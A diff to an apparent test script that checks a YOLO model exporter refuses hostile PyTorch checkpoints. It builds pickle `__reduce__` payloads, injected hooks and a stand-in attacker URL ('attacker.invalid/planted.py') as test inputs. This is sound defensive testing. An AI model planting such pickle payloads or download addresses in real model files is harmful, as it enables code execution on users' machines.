@@ -6,7 +6,6 @@ CI does not have the environment of export-env/. Run it in that environment, on 
 It trains on made pictures with random weights, and it needs no download. The folder must be new.
 """
 
-import contextlib
 import os
 import shutil
 import sys
@@ -53,66 +52,73 @@ def refused(source: Path, out: Path, message: str) -> None:
         raise AssertionError(f"{source} was not refused")
 
 
-class OpenFile:
-    """A stand-in for a file that calls a permitted class with a path. On Windows the path can be on another computer."""
+class Call:
+    """A stand-in for a hostile file: a full pickle load of it calls `function` with `args`."""
 
-    def __init__(self, path: Path):
-        self.path = str(path)
+    def __init__(self, function, *args):
+        self.call = function, args
 
     def __reduce__(self):
-        from ultralytics.nn.tasks import DetectionModel
-
-        return DetectionModel, (self.path,)
+        return self.call
 
 
-def check_addresses(work: Path, pose: Path) -> None:
-    """A checkpoint that names a file or an address must not make ultralytics open it, also not in the comparison."""
+def check_hostile_files(work: Path, trained: Path) -> None:
+    """Prepared files: nothing in them runs, and they open no file and no address."""
     import numpy as np
     import torch
-    from ultralytics.utils import checks, downloads
+    from ultralytics.nn.tasks import DetectionModel
+    from ultralytics.utils import checks
 
     from ultralytics_exporter.export.compare import compare
 
-    torch.save({"model": OpenFile(work / SECRET / "yolo26n" / "data.yaml")}, work / "opens.pt")
-    refused(work / "opens.pt", work / "refused", "holds more than")
+    empty, marker = work / "refused", work / "marker"
+    attack = Call(open, str(marker), "w")
 
-    # With no class names, ultralytics opens the dataset of the checkpoint. It saves this address as `planted.py` in the current folder.
-    content = load(pose).ckpt
-    content["model"].names, content["ema"] = {}, None
-    content["train_args"] = {**content["train_args"], "data": "https://attacker.invalid/planted.py."}
-    torch.save(content, work / "address.pt")
-    model = load(work / "address.pt")
-    assert model.overrides["data"] is None
+    def prepared(name: str, **changes) -> Path:
+        content = torch.load(trained, weights_only=False)  # A file that this script made.
+        content["ema"] = None
+        first = content["model"].model[0]
+        first._forward_pre_hooks[7] = changes.pop("hook", None) or torch.nn.Identity
+        first.forward = changes.pop("forward", None) or torch.nn.Identity
+        content["model"].yaml.update(changes.pop("yaml", {}))
+        content["model"].names = changes.pop("names", content["model"].names)
+        torch.save({**content, **changes}, work / name)
+        return work / name
+
+    # The model is good, and the hostile parts are not in the result.
+    hostile = prepared("hook.pt", hook=attack, forward=attack, extra=attack, train_args={"imgsz": 160, "data": "https://attacker.invalid/planted.py."})
+    model = load(hostile)
+    first = model.model.model[0]
+    assert not first._forward_pre_hooks and "forward" not in vars(first) and model.overrides["data"] is None
+    files, _ = convert(hostile, work / "out", "hook", precisions=("fp32",))
+    compare(model, files["fp32"], np.full((160, 160, 3), 90, np.uint8), 160, 3)
+
+    layer = [[-1, 1, "TorchVision", [512, "mobilenet_v3_small", "DEFAULT", True, 2]]]
+    refused(prepared("layer.pt", yaml={"backbone": layer}), empty, "has the layer TorchVision")
+    refused(prepared("size.pt", yaml={"nc": attack}), empty, "cannot read")
+    for name, content in {
+        "code.pt": {"model": attack},
+        "opens.pt": {"model": Call(DetectionModel, str(work / SECRET / "yolo26n" / "data.yaml"))},
+        "builds.pt": {"model": Call(DetectionModel, {"nc": 1, "backbone": layer, "head": []})},
+    }.items():
+        torch.save(content, work / name)
+        refused(work / name, empty, "cannot read")
+    torch.jit.script(torch.nn.Linear(2, 2)).save(work / "script.pt")
+    refused(work / "script.pt", empty, "cannot read")
     try:
-        read_model(model)
+        read_model(load(prepared("names.pt", names={})))
     except ValueError as error:
         print("refused:", error)
     else:
         raise AssertionError("a model with no class names was not refused")
-    asked = []
-    downloads.is_url = lambda *_, **__: True
-    downloads.safe_download, stop = lambda *a, **k: asked.append((a, k)), downloads.safe_download
-    files, _ = convert(work / "address.pt", work / "out", "address", precisions=("fp32",))  # This also puts the stop back.
-    assert downloads.safe_download is stop
     try:
         checks.check_file("https://attacker.invalid/planted.py.")
     except PermissionError:
         pass
     else:
         raise AssertionError("ultralytics can download")
-    with contextlib.suppress(AttributeError):  # With no class names, ultralytics looks for the dataset, and then it cannot run the model.
-        compare(model, files["fp32"], np.full((160, 160, 3), 90, np.uint8), 160, 3)
-    assert not asked and not list(Path.cwd().glob("planted*"))
-
-
-class Attack:
-    """A stand-in for a hostile checkpoint: a full pickle load of it makes one empty file."""
-
-    def __init__(self, marker: Path):
-        self.marker = str(marker)
-
-    def __reduce__(self):
-        return open, (self.marker, "w")
+    assert not marker.exists(), "the code of a checkpoint ran"
+    assert not list(Path.cwd().glob("planted*"))
 
 
 def main(work: Path) -> None:
@@ -148,16 +154,13 @@ def main(work: Path) -> None:
     refused(train(work, "yolo11n"), empty, "needs NMS")
     refused(work / SECRET, empty, "weights/best.pt")
     (work / "damaged.pt").write_bytes(b"not a checkpoint")
-    refused(work / "damaged.pt", empty, "damaged")
-    torch.save({"model": Attack(work / "marker")}, work / "attack.pt")
-    refused(work / "attack.pt", empty, "holds more than")
-    assert not (work / "marker").exists(), "the code of the checkpoint ran"
+    refused(work / "damaged.pt", empty, "cannot read")
     for content in (torch.zeros(3), [1], torch.nn.Linear(2, 2), {"model": torch.nn.Linear(2, 2)}):
         torch.save(content, work / "other.pt")
-        refused(work / "other.pt", empty, "damaged")
+        refused(work / "other.pt", empty, "cannot read")
     shutil.make_archive(str(work / "archive"), "zip", work / SECRET / "yolo26n" / "labels")
-    refused(Path(shutil.move(work / "archive.zip", work / "archive.pt")), empty, "damaged")
-    check_addresses(work, runs["yolo26n-pose"] / "weights" / "best.pt")
+    refused(Path(shutil.move(work / "archive.zip", work / "archive.pt")), empty, "cannot read")
+    check_hostile_files(work, runs["yolo26n"] / "weights" / "best.pt")
     print("all checks passed")
 
 
